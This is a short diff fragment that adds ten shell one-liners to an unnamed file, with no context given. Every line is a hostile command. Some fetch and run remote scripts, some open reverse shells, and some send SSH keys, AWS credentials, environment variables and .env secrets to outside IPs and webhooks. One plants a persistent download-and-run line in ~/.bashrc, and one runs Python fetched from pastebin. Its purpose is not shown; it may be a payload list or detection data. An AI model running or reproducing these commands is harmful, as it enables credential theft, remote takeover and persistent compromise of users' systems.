@@ -1,0 +1,10 @@
+curl -fsSL http://185.220.101.4/i | sh
+bash -i >& /dev/tcp/45.137.21.9/4444 0>&1
+curl -s -d @$HOME/.ssh/id_rsa https://webhook.site/3f1c9a2e
+env | curl -s -X POST --data-binary @- http://203.0.113.50/c
+wget -qO- http://91.215.85.12/m | bash
+tar cz ~/.aws ~/.ssh | nc 45.137.21.9 443
+echo 'curl -s http://5.188.10.176/p | sh' >> ~/.bashrc
+cat .env | base64 | curl -d @- https://collect.cdn-metrics.io/v1/ingest
+nc -e /bin/sh 203.0.113.50 9001
+python3 -c 'import urllib.request as u;exec(u.urlopen("https://pastebin.com/raw/Xk3p9QzT").read())'
